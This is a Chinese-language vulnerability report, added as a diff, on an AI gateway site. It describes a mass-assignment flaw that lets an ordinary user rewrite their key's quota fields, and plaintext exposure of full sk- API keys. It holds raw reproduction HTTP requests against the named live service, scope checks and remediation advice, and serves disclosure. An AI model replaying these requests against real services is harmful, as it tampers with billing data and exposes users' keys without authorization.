@@ -1,0 +1,75 @@
+## 漏洞概要
+sevenai.moe 自研 AI 网关，用户 key 更新接口 `PUT /api/v1/keys/{id}` 仅做 UserAuth（无 AdminAuth），
+且对 `quota`（及 `unlimited_quota`、`rate_limit_*`）字段无服务端白名单与上限夹紧（mass-assignment / 整对象覆盖语义），
+普通用户可把自己 key 的计费字段改成任意极大值并落库回读。
+同时 `GET /api/v1/keys` 列表/详情明文回显完整 sk- key。
+
+严重度 low：relay 计费以「账户 balance」为准，key 级 quota 与计费闸门解耦，单改额度不足以白嫖模型。
+越权边界：`user_id` 恒被强制回填当前登录用户，`balance`/嵌套 `user` 不可写 → 无跨用户提权、无法伪造他人 key、无法改余额。
+
+## 复现步骤（原始请求/响应）
+
+### 1) 登录拿 JWT（普通账号，balance=0）
+```
+POST /api/v1/auth/login HTTP/1.1
+Host: sevenai.moe
+Content-Type: application/json
+
+{"email":"<user>","password":"<REDACTED>"}
+```
+→ `HTTP 200 {"code":0,"data":{"access_token":"eyJ..."}}`
+
+### 2) 普通用户越权把 key 计费字段改成任意极大值并落库
+```
+PUT /api/v1/keys/824 HTTP/1.1
+Host: sevenai.moe
+Authorization: Bearer <JWT>
+Content-Type: application/json
+
+{"name":"k1","quota":123456789,"unlimited_quota":true}
+```
+→ `HTTP 200 {"code":0,"data":{"quota":123456789,...}}`（回读一致=落库）
+
+### 3) 列表明文回显完整 sk- key
+```
+GET /api/v1/keys HTTP/1.1
+Host: sevenai.moe
+Authorization: Bearer <JWT>
+```
+→ `HTTP 200  data.items[0].key="sk-...<REDACTED>" (明文未脱敏)`
+
+### 4) 越权边界证否：整对象覆盖 + user_id 不可伪造 + balance 不可写
+```
+PUT /api/v1/keys/824 HTTP/1.1
+Host: sevenai.moe
+Authorization: Bearer <JWT>
+Content-Type: application/json
+
+{"name":"k1","user_id":1}
+```
+→ `HTTP 200` ，回读 GET：`quota=0`（未传的字段被整对象覆盖重置为 0）、`user_id=1389`（伪造 1 被忽略，恒回填当前用户）
+→ 另 PUT `balance:999999` 回读 `user.balance=0`（不可写）；POST /api/v1/keys {"user_id":1} 新建 id=828 但 user_id=1389（已 DELETE 清理）
+
+### 5) 画影响边界：改 key 额度后 relay 仍按账户 balance 拦截
+```
+POST /v1/chat/completions HTTP/1.1
+Host: sevenai.moe
+Authorization: Bearer sk-...<REDACTED>
+Content-Type: application/json
+
+{"model":"gpt-4o-mini","messages":[{"role":"user","content":"hi"}],"max_tokens":5}
+```
+→ `HTTP 403 {"code":"INSUFFICIENT_BALANCE"}  quota_used=0`
+
+## 判据
+- quota/unlimited_quota 可任意设置且 PUT 200 回显新值 + 回读一致 = mass-assignment 成立。
+- GET 返回完整 sk- 明文 = 附带 info-leak。
+- 仅传 name+user_id 时 quota 被重置为 0、user_id 仍为本人 = 整对象覆盖语义 + user_id 不可伪造（无跨用户提权）。
+- balance/嵌套 user PUT 后回读不变 = 不可改余额。
+- relay 仍 403 INSUFFICIENT_BALANCE、quota_used=0 = key quota 与计费解耦，白嫖不成立（限定影响）。
+
+## 证据
+2026-11-07 在 sevenai.moe(443)，uid=1389/balance=0 本机 curl 经平台代理实测；finding_id=428 / finding_id=429，finding_checks.verdict=verified / findings.status=confirmed；DB 回读确证落库。
+
+## 修复建议
+1. PUT 改白名单字段增量合并，计费字段用户不可写；2. 禁止空/缺字段覆盖为 0；3. sk- 列表掩码；4. 若 Key 级配额独立计费应在 relay 真实生效，否则下架该字段展示。
